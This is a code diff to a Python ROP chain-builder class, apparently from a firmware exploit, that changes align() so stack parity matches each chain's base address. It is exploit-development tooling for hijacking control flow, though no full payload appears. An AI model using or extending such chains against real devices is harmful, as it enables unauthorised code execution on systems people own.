@@ -177,10 +177,22 @@ class Rop:
             raise RuntimeError('No R8-loading gadget available for this firmware')
 
     def align(self):
-        """Add NOP if needed so the NEXT function call lands at an odd index.
+        """Add NOP if needed so the NEXT function call lands on the correct
+        parity for this chain's absolute base address.
+
         Call this before starting a pop_rdi/rsi/rdx/rcx + call sequence.
-        Any number of 2-entry pops followed by a 1-entry call preserves parity."""
-        if (self.pos() // 8) % 2 == 0:
+        Any number of 2-entry pops followed by a 1-entry call preserves parity.
+
+        A chain base that is 8 mod 16 (e.g. BUF-derived bases for buf_hdr
+        0x49cb0/0x49970, where base = N + buf_hdr + 0x28 + chain offset)
+        needs the opposite parity so function entry RSP stays 16-byte aligned;
+        the original rule assumed base % 16 == 0. For 16-aligned bases the
+        behaviour is unchanged."""
+        if getattr(self, 'legacy_align', False):
+            want_odd = True
+        else:
+            want_odd = (self.base & 0xF) == 0
+        if ((self.pos() // 8) % 2 == 1) != want_odd:
             self.nop()
 
     def notif(self, addr): self.align(); self.pop_rdi(addr); self.call_n(self.fw.sn['sendnotif'])
